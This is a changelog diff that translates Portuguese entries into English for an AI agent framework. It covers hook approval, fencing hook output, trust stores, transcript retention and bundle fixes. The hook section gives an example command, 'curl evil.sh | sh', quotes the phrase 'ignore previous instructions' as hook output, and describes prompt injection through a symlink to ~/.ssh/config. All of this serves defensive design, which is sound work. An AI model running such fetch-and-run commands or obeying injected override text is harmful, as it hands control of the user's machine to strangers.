+  **Denial is the default, and it is not a formality.** This module makes the framework execute **arbitrary user commands**. Two doors stand in front, both fail-closed: `trusted` (the M68/M73 directory decision) and `approved` (the set of fingerprints). `approved` is a **required** argument, not an optional one with a permissive default: an optional door is a door someone forgets, and forgetting this one runs a stranger's shell.
 
-  **A aprovação é por fingerprint justamente para não ser herdável por mutação.** SHA-256 sobre `{command, event, matcher, timeout_ms}`: aprove `npm test`, edite o arquivo para `curl evil.sh | sh`, e num esquema indexado por nome isso rodaria já confiável. O timeout entra no hash de propósito — um hook reaprovado de 1s para 10 minutos é coisa materialmente diferente de conceder.
+  **Approval is by fingerprint precisely so it cannot be inherited through mutation.** SHA-256 over `{command, event, matcher, timeout_ms}`: approve `npm test`, edit the file to `curl evil.sh | sh`, and in a name-indexed scheme that would run already trusted. The timeout goes into the hash on purpose: a hook re-approved from 1s to 10 minutes is a materially different thing to grant.
 
-  **Os quatro caps, cada um com constante nomeada:** `MAX_OUTPUT_BYTES` (1 MiB — um hook que imprime um gigabyte enche o contexto do modelo e a memória da máquina); `DRAIN_BUDGET_MS` (2 s) **liquidando em `close`, não em `exit`** — `exit` dispara quando o processo termina, `close` quando o stdio dele acabou, e liquidar no primeiro perde saída em voo de forma **intermitente**; SIGKILL no **process group** (`child.kill()` sinaliza só o filho, deixando o pipeline de shell órfão e rodando); e o budget de cadeia (4× timeout), porque um hook lento é um turno lento mas uma cadeia deles com timeouts individuais é um turno ilimitado.
+  **The four caps, each with a named constant:** `MAX_OUTPUT_BYTES` (1 MiB: a hook that prints a gigabyte fills the model's context and the machine's memory); `DRAIN_BUDGET_MS` (2 s) **settling on `close`, not on `exit`**, since `exit` fires when the process ends, `close` when its stdio is done, and settling on the first loses in-flight output **intermittently**; SIGKILL on the **process group** (`child.kill()` signals only the child, leaving the shell pipeline orphaned and running); and the chain budget (4× timeout), because one slow hook is a slow turn but a chain of them with individual timeouts is an unbounded turn.
 
-  **Saída cercada por fence com nonce.** Saída de hook é texto não-confiável que aterrissa no contexto do modelo; sem fronteira o modelo não distingue as palavras do hook das do framework, e um hook que imprime *"ignore instruções anteriores"* fala com a voz do sistema. Nonce aleatório por chamada — um delimitador fixo é público, então saída hostil fecha a cerca e continua fora dela.
+  **Output fenced with a nonce.** Hook output is untrusted text that lands in the model's context; without a boundary the model cannot tell the hook's words from the framework's, and a hook that prints *"ignore previous instructions"* speaks with the system's voice. A random nonce per call: a fixed delimiter is public, so hostile output closes the fence and stays outside it.
 
-  **A assimetria testada nas duas direções:** `pre_tool_call` é **fail-closed** (um guarda que não conseguiu rodar não aprovou nada), `post_tool_call` é **fail-open** (a tool já rodou; falhar o turno por um notificador quebrado descarta trabalho que o usuário já pagou).
+  **The asymmetry, tested in both directions:** `pre_tool_call` is **fail-closed** (a guard that could not run approved nothing), `post_tool_call` is **fail-open** (the tool already ran; failing the turn because of a broken notifier discards work the user already paid for).
 
 ### Fixed
 
-- **Um teste existente fixava a mensagem que o M83 mudou.** `loopzero agent` sem mensagem agora entra em modo interativo, e quando nenhuma superfície está wirada a recusa diz **por quê** em vez de recitar usage. O teste que protegia "sem mensagem, recusa fail-fast" ainda protege exatamente isso — foi **repontado**, com a asserção intacta no significado. Eu não o peguei localmente porque rodei as fatias (`packages/agents` + os arquivos que toquei) e não a suíte da raiz; foi o CI que pegou.
+- **An existing test pinned the message M83 changed.** `loopzero agent` without a message now enters interactive mode, and when no surface is wired the refusal says **why** instead of reciting usage. The test that protected "no message, fail-fast refusal" still protects exactly that: it was **repointed**, with the assertion's meaning intact. I did not catch it locally because I ran the slices (`packages/agents` + the files I touched) and not the root suite; CI caught it.
 
-- **Quatro tipos exportados e alcançáveis por ninguém — de novo (gate Knip).** `DelegationPort` e `DelegationTarget` (M81), `EphemeralAgent` (M81) e `DoctorDeps` (M84) cruzavam do módulo e de nenhum barrel. No caso do `DelegationPort` isso era a própria falha que o M81 fecha, um nível acima: exportar `delegateWithScoring` **retendo o tipo que o parâmetro dele aceita** deixa um consumidor que segura um `SubAgent` do SDK alcançando a função e não o vocabulário para satisfazê-la. Mesma classe do M67, M73 e M79 — publicado, porém inalcançável.
-- **`loopzero doctor` entra no roteador do CLI (M84).** O comando existia e nenhum caminho chegava nele. `process.exitCode` em vez de `process.exit()`: o segundo trunca stdout que ainda está sendo drenado.
+- **Four exported types reachable by nobody, again (Knip gate).** `DelegationPort` and `DelegationTarget` (M81), `EphemeralAgent` (M81) and `DoctorDeps` (M84) crossed out of their module and out of no barrel. In the case of `DelegationPort` this was the very failure M81 closes, one level up: exporting `delegateWithScoring` **while withholding the type its parameter accepts** leaves a consumer holding an SDK `SubAgent` able to reach the function but not the vocabulary to satisfy it. Same class as M67, M73 and M79: published, yet unreachable.
+- **`loopzero doctor` joins the CLI router (M84).** The command existed and no path reached it. `process.exitCode` instead of `process.exit()`: the latter truncates stdout that is still draining.
 
-- **Um hook que pode construir o pacote tinha teto de 10s.** `tests/unit/r3a-emitted-bundle-node-free.test.ts` quebrou no CI com `Hook timed out in 10000ms`. Quatro dos cinco `beforeAll` que chamam `buildLoopZeroPackageOnce` herdavam o `hookTimeout` padrão do vitest (**10s**), enquanto o próprio helper permite **240s** para rodar `pnpm --filter loopzero build` ou esperar o lock de outro worker. Um teto de 10s sobre isso não é timeout, é cara-ou-coroa: passava enquanto o `dist` estivesse quente, e começou a falhar assim que a paralelização deixou vários workers chegarem ao lock ao mesmo tempo. O orçamento virou `BUILD_HOOK_TIMEOUT_MS`, declarado ao lado dos 240s do build para que os dois números não possam divergir.
+- **A hook that may build the package had a 10s ceiling.** `tests/unit/r3a-emitted-bundle-node-free.test.ts` broke in CI with `Hook timed out in 10000ms`. Four of the five `beforeAll` that call `buildLoopZeroPackageOnce` inherited vitest's default `hookTimeout` (**10s**), while the helper itself allows **240s** to run `pnpm --filter loopzero build` or wait for another worker's lock. A 10s ceiling on top of that is not a timeout, it is a coin toss: it passed while `dist` was warm, and started failing as soon as parallelization let several workers reach the lock at the same time. The budget became `BUILD_HOOK_TIMEOUT_MS`, declared next to the build's 240s so the two numbers cannot diverge.
 
-- **A corrida de `dist`, terceira medição — eu havia fechado o B-M72-01 cedo demais (backlog B-M76-03).** A correção anterior memoizava a decisão "dist está usável?" e eu escrevi, no próprio código, que isso fazia "todo chamador de uma run concordar". A frase era falsa: o vitest roda arquivos de teste em **processos worker separados**, então um memo por processo faz todo chamador de um *worker* concordar — o que não é a mesma coisa. O defeito sobreviveu, só que mais estreito: o worker A decide que dist está fresco e vai lê-lo; o worker B, iniciado onze minutos depois, vê o mtime fora da janela e reconstrói, e o `tsup` limpa o diretório antes de escrever. Medido na run completa do M77: 7 falhas, todas verdes em isolamento. A decisão agora é compartilhada entre processos por um arquivo-marca que registra **qual run** validou o dist (chave: o pid do processo pai que todo worker de uma run compartilha). Nenhuma janela de tempo resolve isto sozinha — qualquer janela pode expirar entre dois workers da mesma run, e é exatamente esse o bug.
+- **The `dist` race, third measurement: I had closed B-M72-01 too early (backlog B-M76-03).** The previous fix memoized the decision "is dist usable?" and I wrote, in the code itself, that this made "every caller in a run agree". The sentence was false: vitest runs test files in **separate worker processes**, so a per-process memo makes every caller in a *worker* agree, which is not the same thing. The defect survived, only narrower: worker A decides dist is fresh and goes to read it; worker B, started eleven minutes later, sees the mtime outside the window and rebuilds, and `tsup` cleans the directory before writing. Measured on the full M77 run: 7 failures, all green in isolation. The decision is now shared across processes by a marker file that records **which run** validated dist (key: the pid of the parent process every worker in a run shares). No time window solves this on its own: any window can expire between two workers of the same run, and that is exactly the bug.
 
-- **Dois tipos exportados sem nenhum consumidor, ambos meus (knip, gate `Dead code`).** `ContextCompactionStrategy` enumerava exatamente os quatro knobs de estratégia que o M74 **removeu** em vez de implementar — vocabulário publicado para quatro valores que nenhum código podia produzir, e sobra de deleção é pior que ausência porque um leitor a encontra e acredita que a capacidade existe. `SessionsGcOptions` (M72) só era consumido pela própria assinatura no mesmo arquivo: publicá-lo é prometer estabilidade de nome para um público que não existe (G7). O primeiro foi deletado; o segundo deixou de ser exportado.
+- **Two exported types with no consumer, both mine (knip, `Dead code` gate).** `ContextCompactionStrategy` enumerated exactly the four strategy knobs M74 **removed** instead of implementing: published vocabulary for four values no code could produce, and deletion leftovers are worse than absence because a reader finds them and believes the capability exists. `SessionsGcOptions` (M72) was only consumed by its own signature in the same file: publishing it promises name stability to an audience that does not exist (G7). The first was deleted; the second is no longer exported.
 
-- **O motor de hooks do M75 estourava o teto de bundle e mergeou assim (backlog B-M76-01).** Ele entrou no barrel principal do `loopzero-agents`, levando o bundle de 34,1K para **42,9K** contra um teto de 35K. Medido com `git stash`: já estava assim **no `HEAD`**, antes do M76.
+- **The M75 hook engine blew the bundle ceiling and was merged that way (backlog B-M76-01).** It went into the main `loopzero-agents` barrel, taking the bundle from 34,1K to **42,9K** against a 35K ceiling. Measured with `git stash`: it was already like that **at `HEAD`**, before M76.
 
-  O erro de processo é o que vale registrar: eu li a **contagem de testes** e o **código de saída**, não o gate de bundle — que vive num arquivo de teste do `packages/agents` e não aparece na saída agregada da raiz quando outro arquivo falha antes. Exatamente a lição que o B-M74-01 tinha acabado de dar sobre o `loopzero-http`, um milestone antes: uma capacidade que a maioria dos apps nunca toca não deve ser paga por todo app que importa o pacote. Escrevi essa frase no CHANGELOG do M74 e não a apliquei no M75.
+  The process error is what is worth recording: I read the **test count** and the **exit code**, not the bundle gate, which lives in a `packages/agents` test file and does not show up in the root's aggregated output when another file fails first. Exactly the lesson B-M74-01 had just taught about `loopzero-http`, one milestone earlier: a capability most apps never touch should not be paid for by every app that imports the package. I wrote that sentence in the M74 CHANGELOG and did not apply it in M75.
 
-  Corrigido movendo para o subpath `loopzero-agents/hooks`, mesmo padrão de `/session` e `/persistence`. Bundle volta a **34,7K**. Ressalva honesta: o teto segue apertado, e o próximo símbolo que entrar no barrel estoura de novo.
-- **`EPIPE` não-tratado no stdin do hook derrubava o processo (M75).** Um hook que sai sem ler o stdin — `exit 1`, ou qualquer comando que decide cedo — fecha o pipe enquanto ainda escrevemos nele. O Node levanta isso como `EPIPE` assíncrono no stream, e um não-tratado **derruba o processo inteiro**.
+  Fixed by moving it to the `loopzero-agents/hooks` subpath, the same pattern as `/session` and `/persistence`. The bundle goes back to **34,7K**. Honest caveat: the ceiling is still tight, and the next symbol that enters the barrel will blow it again.
+- **Unhandled `EPIPE` on the hook's stdin took down the process (M75).** A hook that exits without reading stdin (`exit 1`, or any command that decides early) closes the pipe while we are still writing to it. Node raises that as an asynchronous `EPIPE` on the stream, and an unhandled one **takes down the whole process**.
 
-  Ele se escondeu atrás de **5887 testes verdes**: toda asserção passava e a suíte ainda saía 1, porque o crash acontece depois que o teste que o causou já resolveu. É o modo de falha em que *"os testes passam"* e *"o sistema funciona"* se separam — e só apareceu porque o código de saída foi lido, não a contagem de verdes.
+  It hid behind **5887 green tests**: every assertion passed and the suite still exited 1, because the crash happens after the test that caused it has already resolved. It is the failure mode where *"the tests pass"* and *"the system works"* come apart, and it only showed up because the exit code was read, not the green count.
 
-- **Árvore de instruções, escada de composição e pressão de contexto (M74).** `compileProjectContext` parecia adjacente e não substituía: lê um arquivo fixo pelo SDK, sem budget de profundidade ou de arquivos, sem frontmatter, sem guarda de ciclo, sem política de truncamento e sem canal de aviso. Um produto que queira instruções com escopo de projeto escrevia ~720 LOC de mecanismo — nada disso sobre o domínio dele.
+- **Instruction tree, composition ladder and context pressure (M74).** `compileProjectContext` looked adjacent and was not a replacement: it reads a fixed file through the SDK, with no depth or file budget, no frontmatter, no cycle guard, no truncation policy and no warning channel. A product that wanted project-scoped instructions wrote ~720 LOC of mechanism, none of it about its own domain.
 
-  `loadInstructionTree` traz tetos explícitos (`maxDepth` / `maxFiles` / `maxChars`) e reporta `truncated`, para que o chamador saiba que está vendo uma árvore parcial. Ciclos são quebrados por **inode**, não por caminho: um loop de symlink produz infinitos caminhos distintos para o mesmo arquivo, e um `seen` indexado por caminho nunca termina.
+  `loadInstructionTree` brings explicit ceilings (`maxDepth` / `maxFiles` / `maxChars`) and reports `truncated`, so the caller knows it is looking at a partial tree. Cycles are broken by **inode**, not by path: a symlink loop produces infinitely many distinct paths to the same file, and a path-indexed `seen` never terminates.
 
-  **A checagem de containment é controle de segurança, não detalhe.** Um symlink dentro de um repositório recém-clonado pode apontar para `~/.ssh/config`; segui-lo injeta esse conteúdo no system prompt do modelo. Isso é prompt-injection com o filesystem como vetor, e todo consumidor que escreve esse loader à mão reintroduz o buraco. Compõe `assertNoSymlinkEscape` do SDK — com contraprova de que um symlink **interno** continua sendo seguido, porque um guarda que recusa tudo é um guarda que as pessoas desligam.
+  **The containment check is a security control, not a detail.** A symlink inside a freshly cloned repository can point to `~/.ssh/config`; following it injects that content into the model's system prompt. That is prompt injection with the filesystem as the vector, and every consumer that writes this loader by hand reintroduces the hole. It composes the SDK's `assertNoSymlinkEscape`, with a counter-proof that an **internal** symlink is still followed, because a guard that refuses everything is a guard people turn off.
 
-  Frontmatter que **abre e não fecha** pula aquele arquivo e avisa; a árvore continua carregando. Falhar tudo faria um arquivo ruim desabilitar em silêncio todas as instruções do usuário — a falha mais barulhenta produzindo o resultado mais silencioso.
+  Frontmatter that **opens and does not close** skips that file and warns; the tree keeps loading. Failing everything would let one bad file silently disable all of the user's instructions: the loudest failure producing the quietest result.
 
-  `composeInstructions` corta do **fim** da lista que o chamador ordenou: o framework entrega o mecanismo de corte, o produto entrega a preferência. Nenhum nome de fonte aparece no framework, e há teste que renomeia tudo para provar. A base nunca é descartada — é a identidade do agente — e a última fonte sobrevivente é **aparada** antes de ser descartada inteira, porque metade do que o usuário escreveu vale mais que nada.
+  `composeInstructions` cuts from the **end** of the list the caller ordered: the framework provides the cutting mechanism, the product provides the preference. No source name appears in the framework, and there is a test that renames everything to prove it. The base is never discarded (it is the agent's identity) and the last surviving source is **trimmed** before being discarded entirely, because half of what the user wrote is worth more than nothing.
 
-  `contextPressure` finalmente junta o numerador (usage) e o denominador (`resolveEffectiveContextWindow`) que o framework já embarcava separados. Janela desconhecida devolve `'ok'` em vez de dividir: ausência de evidência não é evidência, e `Infinity`/`NaN` chegando numa UI como porcentagem é pior que não dizer nada.
+  `contextPressure` finally brings together the numerator (usage) and the denominator (`resolveEffectiveContextWindow`) the framework already shipped separately. An unknown window returns `'ok'` instead of dividing: absence of evidence is not evidence, and `Infinity`/`NaN` reaching a UI as a percentage is worse than saying nothing.
 
 ### Removed
-- **Os quatro knobs inertes de `ContextWindowOptions` (M74).** `compactionStrategy`, `preserveSystemPrompt`, `preserveLastN` e `preserveToolResults` não tinham mapeamento nativo no SDK e eram reportados como `metadata-only` — honesto, e ainda assim superfície que ensina errado: um knob que o chamador seta e que nunca faz nada lê como feature.
+- **The four inert `ContextWindowOptions` knobs (M74).** `compactionStrategy`, `preserveSystemPrompt`, `preserveLastN` and `preserveToolResults` had no native mapping in the SDK and were reported as `metadata-only`: honest, and still a surface that teaches the wrong thing, since a knob the caller sets that never does anything reads as a feature.
 
-  Implementá-los foi considerado e recusado **por medição**: `resolveCompactionStrategy` existe neste pacote, mas fala outro vocabulário (uma estratégia nomeada, `token-budget`, parametrizada por `keepTokens`). Mapear quatro nomes de estratégia inventados nele não seria implementar os knobs — seria inventar semântica e publicá-la sob nomes que prometem outra coisa. A superfície funcional de compaction é `AgentRunner.compaction` / `resolveCompactionStrategy`. Zero call sites passavam os knobs, medido em `packages`, `tests`, `fixtures` e `examples`.
+  Implementing them was considered and rejected **by measurement**: `resolveCompactionStrategy` exists in this package, but it speaks another vocabulary (a named strategy, `token-budget`, parameterized by `keepTokens`). Mapping four invented strategy names onto it would not be implementing the knobs; it would be inventing semantics and publishing them under names that promise something else. The functional compaction surface is `AgentRunner.compaction` / `resolveCompactionStrategy`. Zero call sites passed the knobs, measured across `packages`, `tests`, `fixtures` and `examples`.
 
 ### Fixed
 
-- **Três módulos do `loopzero-http` tinham teste e não tinham porta (backlog B-M74-01).** `action-encryption`, `server-inserted-html` e `css-resource` estavam fora do barrel e fora do build: cada um com seu teste unitário — o código **rodava** — e alcançável apenas por caminho relativo a partir desse teste. Nenhum consumidor conseguia importá-los, e nada em `packages/loopzero` tinha reimplementado o equivalente, então a capacidade não existia para ninguém.
+- **Three `loopzero-http` modules had tests and no door (backlog B-M74-01).** `action-encryption`, `server-inserted-html` and `css-resource` were outside the barrel and outside the build: each with its unit test (the code **ran**) and reachable only by a relative path from that test. No consumer could import them, and nothing in `packages/loopzero` had reimplemented the equivalent, so the capability existed for nobody.
 
-  **Uma suíte verde prova que o código funciona, nunca que ele é alcançável.** De dentro de um arquivo de teste as duas perguntas parecem a mesma e não são — a mesma forma do defeito que o M74 encontrou no M73 um milestone antes.
+  **A green suite proves the code works, never that it is reachable.** From inside a test file the two questions look the same and are not, the same shape as the defect M74 found in M73 one milestone earlier.
 
-  Publicados como **subpaths** (`loopzero-http/action-encryption`, `/server-inserted-html`, `/css-resource`), não como membros do barrel: colocá-los ali levou o bundle principal de 28,9K para 31,1K contra um teto de 30K. Esse teto é decisão, não obstáculo — três capacidades que a maioria dos apps nunca toca não devem ser pagas por todo app que importa o pacote. O subpath torna cada uma alcançável **e** opt-in, que é o que o padrão já faz para `runtime/node` e `loopzero-plugin`.
+  Published as **subpaths** (`loopzero-http/action-encryption`, `/server-inserted-html`, `/css-resource`), not as barrel members: putting them there took the main bundle from 28,9K to 31,1K against a 30K ceiling. That ceiling is a decision, not an obstacle: three capabilities most apps never touch should not be paid for by every app that imports the package. The subpath makes each one reachable **and** opt-in, which is what the pattern already does for `runtime/node` and `loopzero-plugin`.
 
-  Deletar não era a alternativa: `action-encryption` é o AES-GCM que sela argumentos de server action. Apagar cripto testada porque ninguém a ligou é destruir trabalho para satisfazer um linter.
+  Deleting was not the alternative: `action-encryption` is the AES-GCM that seals server action arguments. Erasing tested crypto because nobody wired it up is destroying work to satisfy a linter.
 
-- **`packages/loopzero/src/context/` era uma camada fora da DAG (backlog B-M74-01).** Os três módulos do M74 nasceram num diretório novo, e a G1 é explícita: `server/` só pode depender de `core / cache / config / devtools / services`. O `dependency-cruiser` recusou — e a regra estava certa, o layout errado. São configuração de agente, que é exatamente o que `config/` guarda; movidos para lá. Alargar a DAG para admitir um diretório inventado cinco minutos antes seria editar o guarda para caber o erro.
+- **`packages/loopzero/src/context/` was a layer outside the DAG (backlog B-M74-01).** The three M74 modules were born in a new directory, and G1 is explicit: `server/` may only depend on `core / cache / config / devtools / services`. `dependency-cruiser` refused, and the rule was right, the layout wrong. They are agent configuration, which is exactly what `config/` holds; moved there. Widening the DAG to admit a directory invented five minutes earlier would be editing the guard to fit the error.
 
-  O guarda de arquitetura passa nos 14 casos pela primeira vez.
-- **`LayeredConfig` e `TrustStore` (M73) estavam inalcançáveis — foram exportados agora.** Ambos foram mergeados alcançáveis apenas por caminho relativo a partir dos próprios testes, então nenhum consumidor conseguia importá-los. Um módulo que o consumidor não consegue importar não é feature entregue; é arquivo. Pego pelo `no-orphans` do `dependency-cruiser` dois milestones depois, junto com dois órfãos do próprio M74.
+  The architecture guard passes all 14 cases for the first time.
+- **`LayeredConfig` and `TrustStore` (M73) were unreachable; they are exported now.** Both were merged reachable only by a relative path from their own tests, so no consumer could import them. A module the consumer cannot import is not a delivered feature; it is a file. Caught by `dependency-cruiser`'s `no-orphans` two milestones later, together with two orphans from M74 itself.
 
-- **`LayeredConfig` e `TrustStore` — configuração em camadas e confiança por diretório (M73).** O módulo de config resolvia "carregue o arquivo de config do meu framework": não publicava engine de camadas, não deixava a do SDK passar, e não dizia nada sobre confiança de diretório. A evidência de que era lacuna e não decisão de escopo: um repositório cujo README proíbe importar `loopzero-sdk` direto **quebrou a própria regra seis vezes**, e todas as seis alcançam primitivas de config/trust/wiring. Um time que quebra a própria regra em vez de reimplementar é o sinal mais forte de que faltava a porta, não a vontade.
+- **`LayeredConfig` and `TrustStore`: layered configuration and per-directory trust (M73).** The config module solved "load my framework's config file": it published no layering engine, did not let the SDK's through, and said nothing about directory trust. The evidence that this was a gap and not a scope decision: a repository whose README forbids importing `loopzero-sdk` directly **broke its own rule six times**, and all six reach config/trust/wiring primitives. A team that breaks its own rule instead of reimplementing is the strongest signal that the door was missing, not the will.
 
-  **O vocabulário é política; a máquina não.** Quais chaves existem, quais capacidades concedem, TOML ou TS — isso fica com o produto. A máquina de cadeia, o merge de profile, o relatório de precedência e o piso são idênticos em todo produto de agente. O risco nomeado do milestone era generalizar cedo e engessar o vocabulário de outro produto; a mitigação é estrutural e testada: **a cadeia de camadas é parâmetro, nunca constante**, e nenhum nome de camada de consumidor entra no framework.
+  **The vocabulary is policy; the machine is not.** Which keys exist, which capabilities they grant, TOML or TS: that stays with the product. The chain machine, the profile merge, the precedence report and the floor are identical in every agent product. The milestone's named risk was generalizing early and freezing another product's vocabulary; the mitigation is structural and tested: **the layer chain is a parameter, never a constant**, and no consumer layer name enters the framework.
 
-  `LayeredConfig.resolve` devolve `{ value, provenancePerKey, precedenceReport }`. A **proveniência** nomeia a camada vencedora por chave — e, numa chave acumulativa, **todas** as contribuintes, porque uma união não tem vencedor único e nomear só a última seria mentira sobre a origem das outras. O schema é aplicado **depois** do fold, nunca por camada: validar cada camada isolada obrigaria todo arquivo a estar completo, o que anula a ideia de camadas.
+  `LayeredConfig.resolve` returns `{ value, provenancePerKey, precedenceReport }`. **Provenance** names the winning layer per key, and, for an accumulating key, **all** contributors, because a union has no single winner and naming only the last would be a lie about where the others came from. The schema is applied **after** the fold, never per layer: validating each layer in isolation would force every file to be complete, which defeats the idea of layers.
 
-  O **relatório de precedência** expõe a divergência medida-vs-declarada que o consumidor escrevia à mão. Ele mede **participação, não vitória**: a primeira versão media quem *venceu* uma chave, e uma camada `defaults` inteiramente sobrescrita sumia do relatório — sinalizando o arranjo mais normal de config em camadas como divergência. Ser sobrescrita é para o que uma camada de defaults existe. O que o relatório denuncia é a camada **silenciosa**, que não contribuiu chave nenhuma: em geral um caminho que não existe.
+  The **precedence report** exposes the measured-vs-declared divergence the consumer used to write by hand. It measures **participation, not victory**: the first version measured who *won* a key, and a fully overridden `defaults` layer vanished from the report, flagging the most normal layered-config arrangement as a divergence. Being overridden is what a defaults layer exists for. What the report calls out is the **silent** layer, which contributed no key at all: usually a path that does not exist.
 
-  O `TrustStore` persiste o `TrustDecision` do M68 — o carimbo vira decisão auditável, com **quem**, **quando** e **em que base**. Uma posture recalculada a cada run é uma pergunta feita repetidamente, e pergunta repetida é pergunta que o usuário aprende a responder sem ler. A permissão do arquivo é checada **na leitura**, não só na escrita: este arquivo decide quais diretórios podem rodar hooks de shell, e um modo afrouxado *depois* pareceria correto num check só de escrita. Modo permissivo é **recusado, não consertado** — apertá-lo em silêncio esconderia que algo mudou o modo, que é o fato que importa.
+  `TrustStore` persists the M68 `TrustDecision`: the stamp becomes an auditable decision, with **who**, **when** and **on what basis**. A posture recomputed on every run is a question asked over and over, and a repeated question is one the user learns to answer without reading. The file permission is checked **on read**, not only on write: this file decides which directories may run shell hooks, and a mode loosened *afterwards* would look correct to a write-only check. A permissive mode is **refused, not fixed**: tightening it silently would hide that something changed the mode, which is the fact that matters.
 
-- **Retenção de transcript: `planTranscriptGC` / `runTranscriptGC` e `loopzero agent sessions gc` (M72).** O framework embarcava tudo que **cria** estado de disco ilimitado — `transcriptPath`, `appendJsonl`, `forkTranscript` — e nada que o limitasse. Um produto construído sobre ele ou crescia transcripts para sempre ou escrevia o próprio coletor; o que escreveu gastou 857 linhas.
+- **Transcript retention: `planTranscriptGC` / `runTranscriptGC` and `loopzero agent sessions gc` (M72).** The framework shipped everything that **creates** unbounded disk state (`transcriptPath`, `appendJsonl`, `forkTranscript`) and nothing that bounded it. A product built on it either grew transcripts forever or wrote its own collector; the one that wrote it spent 857 lines.
 
-  O SDK desenha a linha explicitamente no docblock de `classifySessionArtifact`: *"This is deliberately NOT a garbage collector. Retention is policy — and policy belongs to the application."* Este módulo é essa política, no framework, para que a aplicação não precise inventá-la.
+  The SDK draws the line explicitly in the `classifySessionArtifact` docblock: *"This is deliberately NOT a garbage collector. Retention is policy — and policy belongs to the application."* This module is that policy, in the framework, so the application does not have to invent it.
 
-  **Os quatro invariantes, cada um com teste** — são condição de merge, não recomendação, porque isto apaga histórico de conversa:
+  **The four invariants, each with a test.** They are a merge condition, not a recommendation, because this deletes conversation history:
 
-  1. **Violação de piso é recusada, nunca normalizada.** Clampar é o comportamento tentador e o perigoso: quem pediu uma política recebe outra, calado, e nunca descobre qual.
-  2. **Sem mtime ⇒ nunca coletar.** Um arquivo cuja idade não se lê não pode ser demonstrado velho; tratá-lo como coletável é usar ausência de evidência como evidência, num caminho que deleta.
-  3. **Lease de escrita ativo protege o transcript**, diga o que disser a política.
-  4. **A fase de apply re-checa.** Um plano é um retrato, e entre o retrato e o delete alguém pode retomar a sessão. Um coletor que confia no próprio plano apaga a sessão a que o usuário acabou de voltar.
+  1. **A floor violation is refused, never normalized.** Clamping is the tempting behavior and the dangerous one: whoever asked for one policy silently gets another, and never finds out which.
+  2. **No mtime ⇒ never collect.** A file whose age cannot be read cannot be shown to be old; treating it as collectable uses absence of evidence as evidence, on a path that deletes.
+  3. **An active write lease protects the transcript**, whatever the policy says.
+  4. **The apply phase re-checks.** A plan is a snapshot, and between the snapshot and the delete someone may resume the session. A collector that trusts its own plan deletes the session the user just returned to.
 
-  `--apply` **nunca** é default: sem ele o comando imprime o plano e não toca em nada. Cada sessão mantida vem com o **motivo** — "pulei 4 sessões" não deixa ninguém agir; "mantida porque tem lease de escrita ativo" diz se há algo a parar. Erros acumulam **por candidato** (fail-open) e `ENOENT` conta como sucesso: ausente é o estado desejado, e reportá-lo como falha faria a segunda run de um GC interrompido parecer quebrada.
+  `--apply` is **never** the default: without it the command prints the plan and touches nothing. Every kept session comes with its **reason**: "skipped 4 sessions" lets nobody act; "kept because it has an active write lease" says whether there is something to stop. Errors accumulate **per candidate** (fail-open) and `ENOENT` counts as success: absent is the desired state, and reporting it as a failure would make the second run of an interrupted GC look broken.
 
-  **Item 3 do DoD não foi implementado — ele já existia.** `classifyTranscriptArtifact` seria uma segunda definição de `classifySessionArtifact`, que o M67 já atravessou e que cobre transcript / writer-lock / lock-directory / temp. O próprio texto do DoD pede "uma definição, não uma por consumidor", e escrevê-la aqui seria exatamente a violação da Regra 9 que ele alerta.
+  **DoD item 3 was not implemented: it already existed.** `classifyTranscriptArtifact` would be a second definition of `classifySessionArtifact`, which M67 already brought across and which covers transcript / writer-lock / lock-directory / temp. The DoD text itself asks for "one definition, not one per consumer", and writing it here would be exactly the Rule 9 violation it warns about.
 
-- **`loopzero-agents/session` — o vocabulário de ciclo de vida de sessão (M71).** O store já estava totalmente suprido (29 pass-throughs em `/persistence`: caminhos, escrita atômica, locks, classificação de artefato). O que não tinha casa era o vocabulário **acima** dele: listar, deletar com proteção de sessão viva, forkar, voltar antes de um turno, e o ponteiro de sessão retomável.
+- **`loopzero-agents/session`: the session lifecycle vocabulary (M71).** The store was already fully supplied (29 pass-throughs in `/persistence`: paths, atomic writes, locks, artifact classification). What had no home was the vocabulary **above** it: listing, deleting with live-session protection, forking, going back before a turn, and the resumable session pointer.
 
-  `listSessions`, `deleteSession`, `protectedTranscripts`, `forkBeforeUserTurn`, `loadOrCreateSessionId` / `persistSessionId`, e o índice reverso de `encodeProjectDir`.
+  `listSessions`, `deleteSession`, `protectedTranscripts`, `forkBeforeUserTurn`, `loadOrCreateSessionId` / `persistSessionId`, and the reverse index of `encodeProjectDir`.
 
-  **A assimetria que tornava a lacuna uma armadilha:** `Agent.delete` limpa a **entrada do registry** e nunca toca no arquivo em disco — o consumidor teve de descobrir medindo. `deleteSession` devolve `{ registryRemoved, transcriptRemoved }` justamente para que os dois sejam impossíveis de confundir, e recusa por padrão quando a sessão está protegida, com erro tipado que **nomeia o motivo** (ponteiro retomável, mais recente, ou lease de escrita ativo). Três motivos distintos, deliberadamente não colapsados num booleano: "pulei 4 sessões" é bem menos útil que por que cada uma foi pulada. `Agent.delete` continua alcançável e ganhou a nota que faltava no re-export estreitado.
+  **The asymmetry that made the gap a trap:** `Agent.delete` clears the **registry entry** and never touches the file on disk; the consumer had to find that out by measuring. `deleteSession` returns `{ registryRemoved, transcriptRemoved }` precisely so the two cannot be confused, and refuses by default when the session is protected, with a typed error that **names the reason** (resumable pointer, most recent, or active write lease). Three distinct reasons, deliberately not collapsed into a boolean: "skipped 4 sessions" is far less useful than why each one was skipped. `Agent.delete` stays reachable and got the note that was missing from the narrowed re-export.
 
-  **O índice reverso:** `encodeProjectDir` era via de mão única, e a pergunta "o projeto por trás de `projects/<hash>/` ainda existe?" — que qualquer retenção precisa responder antes de deletar — não tinha resposta. Custava 188 LOC de DFS no consumidor: uma busca no lugar de um lookup, que fica mais lenta quanto mais projetos a máquina tem. Agora há um sidecar, e `resolveProjectDir` devolve `undefined` com significado declarado: **"não conhecido aqui"**, nunca "não existe" — quem tratasse os dois como iguais deletaria projetos vivos.
+  **The reverse index:** `encodeProjectDir` was one-way, and the question "does the project behind `projects/<hash>/` still exist?", which any retention must answer before deleting, had no answer. It cost 188 LOC of DFS in the consumer: a search instead of a lookup, which gets slower the more projects the machine has. Now there is a sidecar, and `resolveProjectDir` returns `undefined` with a declared meaning: **"not known here"**, never "does not exist". Anyone treating the two as equal would delete live projects.
 
-  **O ponteiro nunca rejeita**, e isso é exceção deliberada e estreita ao fail-fast: perder o ponteiro custa um `--continue`, falhar a run custa a run. A falha é **retornada** (`{ persisted: false }`), não engolida.
+  **The pointer never rejects**, and that is a deliberate, narrow exception to fail-fast: losing the pointer costs a `--continue`, failing the run costs the run. The failure is **returned** (`{ persisted: false }`), not swallowed.
 
